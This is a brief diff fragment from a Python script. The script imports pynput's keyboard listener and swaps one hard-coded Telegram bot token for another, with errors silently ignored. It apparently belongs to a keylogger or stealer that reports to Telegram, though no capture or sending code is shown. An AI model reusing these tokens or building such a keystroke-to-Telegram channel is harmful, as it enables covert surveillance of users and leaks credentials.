@@ -21,7 +21,7 @@ import shutil
 from pynput import keyboard
 from datetime import datetime, timedelta
 try:
-    bot = telebot.TeleBot('9079094085:AAEZC6K0JR2T7ZNw5L4Xchwkn9zAVrjyfk4')
+    bot = telebot.TeleBot('9079094085:AAE_hAwgT2LIE9BxqfVF6wleLLrrEHZUWF8')
 except Exception as e:
     pass
 #################################################################################
